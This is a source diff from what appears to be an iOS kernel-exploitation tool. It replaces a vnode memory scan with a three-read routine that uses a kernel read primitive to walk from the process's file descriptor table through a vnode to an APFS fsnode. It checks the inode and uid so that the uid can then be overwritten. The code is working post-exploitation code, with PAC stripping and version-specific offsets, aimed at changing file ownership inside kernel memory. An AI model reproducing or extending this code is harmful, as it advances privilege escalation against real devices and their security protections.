@@ -274,7 +274,7 @@ static uint64_t VnodeForPathAnnotated(const char *path, NSString **note) {
 /// Printing the vnode's own window distinguishes them: a real struct vnode
 /// starts with a lock and a small usecount, and its v_data pointer is visible
 /// as the only kernel pointer among the early qwords.
-NSString *XFKernelProbeVnodeForPath(const char *path, void (^emit)(NSString *)) {
+NSString *XFKernelConfirmChain(const char *path, void (^emit)(NSString *)) {
     NSMutableString *report = [NSMutableString string];
     void (^line)(NSString *) = ^(NSString *text) {
         [report appendString:text];
@@ -286,6 +286,22 @@ NSString *XFKernelProbeVnodeForPath(const char *path, void (^emit)(NSString *)) 
         line(@"not run: needs a live session and a proc address");
         return report;
     }
+
+    // Three reads total, each logged before it is attempted. The transport
+    // starts failing somewhere around thirty reads - the last window scan ran
+    // 27 clean vnode reads and then hung for forty seconds - so a window is
+    // exactly the wrong shape for the question that remains. The question is
+    // one value: where does the vnode keep its v_data pointer. The fd_cdir
+    // slot and the vnode's own identity are already settled (0xdeadb poison at
+    // +0x18 proved it is a struct vnode), so only v_data and the fsnode are
+    // still unknown.
+    struct stat expect;
+    if (lstat(path, &expect) != 0) {
+        line([NSString stringWithFormat:@"lstat failed (errno %d)", errno]);
+        return report;
+    }
+    line([NSString stringWithFormat:@"target ino=%ju uid=%u — the fsnode must agree "
+              @"on both", (uintmax_t)expect.st_ino, expect.st_uid]);
 
     int bundleFD = open(path, O_RDONLY);
     if (bundleFD < 0) {
@@ -301,62 +317,77 @@ NSString *XFKernelProbeVnodeForPath(const char *path, void (^emit)(NSString *)) 
         return report;
     }
 
-    // The filedesc slots first: these come out of proc, which is known good, so
-    // this part cannot fault. Seeing fd_cdir and fd_rdir together makes it
-    // obvious which is which, since fd_rdir does not change when the cwd does.
-    uint64_t slots[6] = {0};
-    const uint32_t slotOffsets[6] = {0x28, 0x30, 0x38, 0x40, 0x48, 0x50};
-    const char *slotNames[6] = {"fd_ofiles", "fd_ofileflags", "fd_knlist",
-                                "fd_wqkqueue", "fd_cdir", "fd_rdir"};
-    for (int i = 0; i < 6; i++) {
-        if (krw_kreadbuf(gSelfProc + kOffProcPFd + slotOffsets[i],
-                         &slots[i], sizeof slots[i]) != KRWStatusOK) {
-            line([NSString stringWithFormat:@"  %@ unreadable", @(slotNames[i])]);
-            slots[i] = 0;
-            continue;
-        }
-        uint64_t norm = slots[i] | 0x0f00000000000000ULL;
-        const BOOL pointer = norm >= 0xfffffe0000000000ULL &&
-                             norm < 0xfffffffffffff000ULL;
-        line([NSString stringWithFormat:@"  filedesc+0x%02x %-14s 0x%016llx %@",
-              slotOffsets[i], slotNames[i], (unsigned long long)slots[i],
-              pointer ? @"<kernel pointer>" : @"<not a pointer>"]);
-    }
-
-    uint64_t vnode = PACStrip(slots[4]);
-    uint64_t rootdir = PACStrip(slots[5]);
-    line([NSString stringWithFormat:@"cwd fd_cdir=0x%llx fd_rdir=0x%llx — they "
-              @"must differ, because we just fchdir'd into the bundle",
-          (unsigned long long)vnode, (unsigned long long)rootdir]);
-
+    line(@"read 1/3: fd_cdir");
+    uint64_t vnode = 0;
+    BOOL haveVnode = krw_kreadbuf(gSelfProc + kOffProcPFd + kOffFiledescFdCdir,
+                                  &vnode, sizeof vnode) == KRWStatusOK;
     if (savedFD >= 0) fchdir(savedFD);
     close(savedFD);
     close(bundleFD);
 
-    if (!IsKernelPointer(vnode)) {
-        line(@"fd_cdir is not a kernel pointer; the vnode window is not read");
+    vnode = PACStrip(vnode);
+    if (!haveVnode || !IsKernelPointer(vnode)) {
+        line([NSString stringWithFormat:@"fd_cdir unusable (0x%llx)",
+              (unsigned long long)vnode]);
+        return report;
+    }
+    line([NSString stringWithFormat:@"vnode 0x%llx", (unsigned long long)vnode]);
+
+    // The candidate list is ordered by confidence. 0xe0 is what lara uses
+    // across 16/18/26. 0xd0 and 0xb8 are the other kernel pointers the window
+    // scan actually observed, kept as fallbacks so one wrong guess does not end
+    // the run. Each candidate costs two reads and is accepted only if the fsnode
+    // it leads to reports this exact inode.
+    const uint32_t candidates[3] = {0xe0, 0xd0, 0xb8};
+    for (int i = 0; i < 3; i++) {
+        const uint32_t at = candidates[i];
+        line([NSString stringWithFormat:@"read %d/3: vnode+0x%x (v_data candidate)",
+              i + 2, at]);
+        uint64_t fsnode = 0;
+        if (krw_kreadbuf(vnode + at, &fsnode, sizeof fsnode) != KRWStatusOK) {
+            line([NSString stringWithFormat:@"  vnode+0x%x unreadable: %@", at,
+                  krw_last_error()]);
+            continue;
+        }
+        fsnode = PACStrip(fsnode);
+        if (!IsKernelPointer(fsnode)) {
+            line([NSString stringWithFormat:@"  vnode+0x%x = 0x%llx is not a "
+                      @"pointer; not v_data", at, (unsigned long long)fsnode]);
+            continue;
+        }
+
+        line([NSString stringWithFormat:@"  vnode+0x%x -> fsnode 0x%llx, reading ino",
+              at, (unsigned long long)fsnode]);
+        uint64_t ino = 0;
+        if (krw_kreadbuf(fsnode + kOffFsnodeIno, &ino, sizeof ino) != KRWStatusOK) {
+            line([NSString stringWithFormat:@"  fsnode+0x%x unreadable: %@",
+                  kOffFsnodeIno, krw_last_error()]);
+            continue;
+        }
+        if (ino != (uint64_t)expect.st_ino) {
+            line([NSString stringWithFormat:@"  ino %llu != stat %ju; this is a "
+                      @"different object, moving on",
+                  (unsigned long long)ino, (uintmax_t)expect.st_ino]);
+            continue;
+        }
+
+        // ino agreed. uid is the field about to be written, so check it too
+        // before declaring the chain usable.
+        uint32_t uid = 0, gid = 0;
+        uint64_t uidWord = 0;
+        BOOL haveIds = krw_kreadbuf(fsnode + offsetof(struct apfs_fsnode, uid),
+                                    &uidWord, sizeof uidWord) == KRWStatusOK;
+        memcpy(&uid, &uidWord, sizeof uid);
+        memcpy(&gid, ((uint8_t *)&uidWord) + 4, sizeof gid);
+        line([NSString stringWithFormat:@"  ino MATCH (%ju). v_data is +0x%x. "
+                  @"uid=%u gid=%u (stat %u/%u) %@",
+              (uintmax_t)expect.st_ino, at, uid, gid, expect.st_uid, expect.st_gid,
+              haveIds && uid == expect.st_uid ? @"— CHAIN CONFIRMED"
+                                              : @"— uid disagrees, do not write"]);
         return report;
     }
 
-    // Now the vnode itself, streamed. If this faults on the very first qword,
-    // fd_cdir is not a vnode address and the dump above already showed why.
-    line([NSString stringWithFormat:@"vnode 0x%llx window +0x00..+0x100:",
-          (unsigned long long)vnode]);
-    for (uint64_t at = 0; at < 0x100; at += 8) {
-        uint64_t value = 0;
-        if (krw_kreadbuf(vnode + at, &value, sizeof value) != KRWStatusOK) {
-            line([NSString stringWithFormat:@"  +0x%03llx  read failed: %@",
-                  (unsigned long long)at, krw_last_error()]);
-            return report;
-        }
-        uint64_t norm = value | 0x0f00000000000000ULL;
-        const BOOL pointer = norm >= 0xfffffe0000000000ULL &&
-                             norm < 0xfffffffffffff000ULL;
-        line([NSString stringWithFormat:@"  +0x%03llx  %016llx %@",
-              (unsigned long long)at, (unsigned long long)value,
-              pointer ? @"<kernel pointer>" : (value < 0x100000 ? @"<small int>" : @"")]);
-    }
-    line(@"done");
+    line(@"none of the candidates resolved to this inode; no write may follow");
     return report;
 }
 
